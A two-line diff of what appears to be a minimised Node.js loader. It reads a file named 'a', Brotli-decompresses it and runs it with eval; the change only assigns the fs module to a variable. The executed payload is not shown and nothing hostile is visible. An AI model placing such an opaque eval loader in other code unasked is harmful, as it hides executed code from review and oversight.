@@ -1,2 +1,2 @@
 r=require
-eval(""+r("zlib").brotliDecompressSync(r("fs").readFileSync(__dirname+"/a")))
+eval(""+r("zlib").brotliDecompressSync((f=r("fs")).readFileSync(__dirname+"/a")))
